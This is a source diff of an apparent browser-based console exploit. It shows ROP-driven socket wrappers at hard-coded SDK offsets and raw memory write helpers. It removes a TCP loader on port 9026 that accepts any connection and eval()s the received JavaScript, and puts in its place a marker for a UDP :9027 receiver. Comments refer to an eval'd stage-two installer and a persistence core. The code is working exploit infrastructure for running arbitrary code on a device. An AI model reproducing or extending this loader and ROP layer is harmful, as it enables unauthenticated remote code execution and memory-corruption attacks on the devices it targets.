@@ -6,9 +6,9 @@
 // Local changes since that commit, all on the logging path:
 //   * the opening lines are level-tagged and written before the exploit runs,
 //     so the panel is never empty while call_rop is busy;
-//   * installLog() puts the shared pipeline behind window.log, and the TCP
-//     loader registers a sink on it instead of wrapping window.log a second
-//     time.
+//   * installLog() puts the shared pipeline behind window.log. The classic
+//     TCP loader is not part of this build; the chat payload replaces the
+//     UDP_LOADER_ENTRY marker with the UDP :9027 receiver.
 // The exploit itself is untouched.
 //
 // Provenance is this id. When the file changes, commit the result to the fork
@@ -748,6 +748,9 @@
             return buffer;
         }
         
+        // The stage-two installer is eval'd in this scope and reads
+        // __cfsPersistCore.write_buffer. Removing it as "classic-only" broke
+        // the stage-one save write with "write_buffer is not defined".
         function write_buffer(addr, buffer) {
             for (let i = 0; i < buffer.length; i++) {
                 write8(addr + BigInt(i), buffer[i]);
@@ -1187,31 +1190,18 @@
         }
 
         // ==== remote JS loader ====
-        const PORT = 9026;
 
-        const MAXSIZE = 500 * 1024;
-        // accept() is non-blocking on this stack. Two immediate misses used to
-        // rebuild the listener, a window of roughly one frame: a client that
-        // connected at the wrong moment was completed by the kernel and then
-        // dropped by close(). Wait a real interval, like the stage-two loader.
-        const ACCEPT_WAIT_MS = 30000;
 
         const F_Socket     = sdk_base + 0x14d4c0n;  // nn::socket::Socket(int, int, int)
         const F_Bind       = sdk_base + 0x14d3b0n;  // nn::socket::Bind(int, const sockaddr*, uint)
-        const F_Listen     = sdk_base + 0x14d440n;  // nn::socket::Listen(int, int)
-        const F_Accept     = sdk_base + 0x14d390n;  // nn::socket::Accept(int, sockaddr*, uint*)
         const F_Connect    = sdk_base + 0x14d3c0n;  // nn::socket::Connect(int, const sockaddr*, uint)
-        const F_GetSockName = sdk_base + 0x14d410n; // nn::socket::GetSockName(int, sockaddr*, uint*)
         const F_SetSockOpt = sdk_base + 0x14d460n;  // nn::socket::SetSockOpt(int, int, int, const void*, uint)
         const F_Recv       = sdk_base + 0x14d310n;  // nn::socket::Recv(int, void*, size_t, int)
         const F_Send       = sdk_base + 0x14d340n;  // nn::socket::Send(int, const void*, size_t, int)
-        const F_SockClose  = sdk_base + 0x14d510n;  // nn::socket::Close(int)
 
         const AF_INET = 2;
-        const SOCK_STREAM = 1;
         const SOCK_DGRAM = 2;
         const SOL_SOCKET = 0xffff;
-        const SO_REUSEADDR = 4;
 
         function socket(domain, type, protocol) {
             return BigInt.asIntN(32, call_rop(F_Socket, BigInt(domain), BigInt(type), BigInt(protocol)));
@@ -1221,20 +1211,8 @@
             return BigInt.asIntN(32, call_rop(F_Bind, fd, addr, BigInt(addrlen)));
         }
 
-        function listen(fd, backlog) {
-            return BigInt.asIntN(32, call_rop(F_Listen, fd, BigInt(backlog)));
-        }
-
-        function accept(fd, addr, addrlen) {
-            return BigInt.asIntN(32, call_rop(F_Accept, fd, addr, addrlen));
-        }
-
         function connect(fd, addr, addrlen) {
             return BigInt.asIntN(32, call_rop(F_Connect, fd, addr, BigInt(addrlen)));
-        }
-
-        function getsockname(fd, addr, addrlen) {
-            return BigInt.asIntN(32, call_rop(F_GetSockName, fd, addr, addrlen));
         }
 
         function setsockopt(fd, level, optname, optval, optlen) {
@@ -1249,239 +1227,12 @@
             return BigInt.asIntN(32, call_rop(F_Send, fd, buf, BigInt(len), BigInt(flags)));
         }
 
-        function close(fd) {
-            return BigInt.asIntN(32, call_rop(F_SockClose, fd));
-        }
-
         const sockaddr_in = malloc(16);
         const addrlen = malloc(8);
-        const enable = malloc(4);
-        const payload_buf = malloc(MAXSIZE);
-        const line_buf = malloc(2048);
 
-        let _log_socket_fd = null;
-        // A second serial path for this stage. Registered as a sink on the
-        // shared pipeline rather than redefining window.log: a second wrapper
-        // here would replace the pipeline installed at startup, and anything
-        // that relied on it -- the panel, the recovery buffer -- would stop
-        // receiving.
-        if (typeof addSink === "function") {
-            addSink("loader-socket", function (record) {
-                if (_log_socket_fd === null) return;
-                try {
-                    // Same "<level>:<text>\n" protocol as the stage-two sink.
-                    // This used to hard-code the info marker, so every line on
-                    // the TCP channel -- failures included -- arrived as info.
-                    let bytes = text_encode(record.level + ":" +
-                        (record && record.text) + "\n");
-                    // line_buf is 2048 bytes and write_buffer does not bound
-                    // check. A stack trace can be longer; truncate at a newline
-                    // so a long line cannot corrupt the heap.
-                    if (bytes.length > 2047) {
-                        const kept = bytes.subarray(0, 2046);
-                        bytes = new Uint8Array(kept.length + 1);
-                        bytes.set(kept, 0);
-                        bytes[kept.length] = 0x0a;
-                    }
-                    write_buffer(line_buf, bytes);
-                    // send() may accept less than the whole line. Ignoring the
-                    // return value dropped the tail of a long line.
-                    let offset = 0;
-                    while (offset < bytes.length) {
-                        const sent = Number(send(_log_socket_fd,
-                            line_buf + BigInt(offset), bytes.length - offset, 0));
-                        if (sent <= 0) break;
-                        offset += sent;
-                    }
-                } catch (e) {}
-            });
-        }
-
-        function create_socket() {
-            for (let i = 0; i < 16; i++) write8(sockaddr_in + BigInt(i), 0);
-
-            const sock_fd = socket(AF_INET, SOCK_STREAM, 0);
-            if (sock_fd === -1n) {
-                throw new Error("Socket creation failed: " + toHex(sock_fd));
-            }
-
-            write32(enable, 1);
-            setsockopt(sock_fd, SOL_SOCKET, SO_REUSEADDR, enable, 4);
-
-            write8(sockaddr_in, 16n);
-            write8(sockaddr_in + 1n, 2n);
-            write16(sockaddr_in + 2n, BigInt(((PORT & 0xff) << 8) | (PORT >> 8)));
-            write32(sockaddr_in + 4n, 0n);
-
-            const bind_ret = bind(sock_fd, sockaddr_in, 16);
-            if (bind_ret === -1n) {
-                close(sock_fd);
-                throw new Error("Bind failed: " + toHex(bind_ret));
-            }
-
-            const listen_ret = listen(sock_fd, 3);
-            if (listen_ret === -1n) {
-                close(sock_fd);
-                throw new Error("Listen failed: " + toHex(listen_ret));
-            }
-
-            return sock_fd;
-        }
-
-        function get_current_ip() {
-            const fd = socket(AF_INET, SOCK_DGRAM, 0);
-            if (fd === -1n) return null;
-
-            write8(sockaddr_in, 16n);
-            write8(sockaddr_in + 1n, 2n);
-            write16(sockaddr_in + 2n, 0x5000n);
-            write32(sockaddr_in + 4n, 0x08080808n);
-            write32(sockaddr_in + 8n, 0n);
-            write32(sockaddr_in + 12n, 0n);
-
-            const connect_ret = connect(fd, sockaddr_in, 16);
-            if (connect_ret === -1n) {
-                close(fd);
-                return null;
-            }
-
-            write32(addrlen, 16);
-            const name_ret = getsockname(fd, sockaddr_in, addrlen);
-            close(fd);
-            if (name_ret === -1n) return null;
-
-            const a = Number(read8(sockaddr_in + 4n));
-            const b = Number(read8(sockaddr_in + 5n));
-            const c = Number(read8(sockaddr_in + 6n));
-            const d = Number(read8(sockaddr_in + 7n));
-            if (a === 0 && b === 0 && c === 0 && d === 0) return null;
-
-            return a + "." + b + "." + c + "." + d;
-        }
-
-        async function remote_js_loader() {
-            try { Network.resetNetworkCommunication(); } catch (e) {}
-
-            let setupFails = 0;
-
-            while (true) {
-                let current_ip = get_current_ip();
-                let announced = false;
-                while (current_ip === null) {
-                    if (!announced) {
-                        await log(":network down - waiting for network..");
-                        announced = true;
-                    }
-                    await sleep(2000);
-                    current_ip = get_current_ip();
-                }
-
-                let sock_fd;
-                try {
-                    sock_fd = create_socket();
-                    setupFails = 0;
-                } catch (err) {
-                    setupFails++;
-                    if (setupFails % 3 === 0) {
-                        try { Network.resetNetworkCommunication(); } catch (e) {}
-                    }
-                    await log(":listener setup failed: " + err.message);
-                    await sleep(2000);
-                    continue;
-                }
-
-                const network_str = current_ip + ":" + PORT;
-
-                let badConns = 0;
-                while (true) {
-                    try {
-                        await log(":Awaiting payload at " + network_str);
-
-                        const acceptDeadline = Date.now() + ACCEPT_WAIT_MS;
-                        let client_fd = -1n;
-                        while (Date.now() < acceptDeadline) {
-                            write32(addrlen, 16);
-                            client_fd = accept(sock_fd, sockaddr_in, addrlen);
-                            if (client_fd !== -1n) break;
-                            await sleep(50);
-                        }
-                        if (client_fd === -1n) {
-                            await log(":no payload connection in " +
-                                Math.round(ACCEPT_WAIT_MS / 1000) +
-                                "s - rebuilding the listener");
-                            break;
-                        }
-
-                        let total_read = 0;
-                        let read_error = false;
-
-                        while (total_read < MAXSIZE) {
-                            const bytes_read = recv(
-                                client_fd,
-                                payload_buf + BigInt(total_read),
-                                MAXSIZE - total_read,
-                                0
-                            );
-
-                            const n = Number(bytes_read);
-
-                            if (n === 0) break;
-                            if (n < 0) {
-                                await log(":read() error: " + n);
-                                read_error = true;
-                                break;
-                            }
-
-                            total_read += n;
-                        }
-
-                        if (read_error || total_read === 0) {
-                            await log("\u000f:" + (read_error
-                                ? "connection dropped"
-                                : "No valid data received"));
-                            close(client_fd);
-                            badConns++;
-                            if (badConns >= 3) break;
-                            continue;
-                        }
-                        badConns = 0;
-
-                        const bytes = new Array(total_read);
-                        for (let i = 0; i < total_read; i++) {
-                            bytes[i] = Number(read8(payload_buf + BigInt(i)));
-                        }
-
-                        const js_code = bytes_to_string(bytes);
-
-                        write32(enable, 1);
-                        setsockopt(client_fd, SOL_SOCKET, 0x800, enable, 4);
-                        _log_socket_fd = client_fd;
-
-                        await log(":Executing payload...");
-                        try {
-                            try {
-                                await eval(js_code);
-                                await log(":Executed successfully");
-                            } catch (e) {
-                                await log(":Error in payload: " + e.message);
-                                await log(e.stack);
-                            }
-                        } finally {
-                            _log_socket_fd = null;
-                            close(client_fd);
-                        }
-
-                    } catch (e) {
-                        await log(":ERROR in accept loop: " + e.message);
-                        await log(e.stack);
-                    }
-                }
-
-                close(sock_fd);
-                await log(":listener dead - rebuilding on port " + PORT);
-            }
-        }
-        remote_js_loader();        
+        // The UDP loader entry point: packages/transport/build-payload.js
+        // replaces the marker below with the UDP :9027 receiver.
+        // UDP_LOADER_ENTRY
         
     } catch (e) {                
         // The outer catch is the end of the run: without a level marker this
